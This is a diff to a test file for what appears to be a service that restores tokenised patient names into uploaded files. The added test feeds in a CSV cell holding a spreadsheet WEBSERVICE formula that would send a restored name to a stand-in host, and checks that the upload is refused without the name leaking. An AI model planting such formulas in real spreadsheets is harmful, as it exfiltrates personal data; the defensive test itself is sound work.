@@ -170,3 +170,12 @@ def test_d40_stored_detail_with_a_line_break_is_written_on_one_line():
     page = Image.new("RGB", (400, 60), (255, 255, 255))
     _write_value(page, (10, 20, 120, 36), "Example\nTwo  Lines\t2026", 390)
     assert page.getbbox() is not None and any(px != (255, 255, 255) for px in page.getdata())
+
+
+def test_invariant_1_a_file_that_fetches_something_is_refused_with_the_way_on(client, vault):
+    """D-77: with the name in the address of what it fetches, such a file would send it out."""
+    token = vault.token_for("PATIENT", "Maria Gonzalez", "doc")
+    data = f'name,x\n{token},"=WEBSERVICE(""http://a.example/?n=""&A2)"\n'.encode()
+    answer = restore(client, "answer.csv", data)
+    assert (answer.status_code, answer.json()["code"]) == (422, "restore_fetches") and "Gonzalez" not in answer.text
+    assert "paste it into Restore names" in answer.json()["message"]
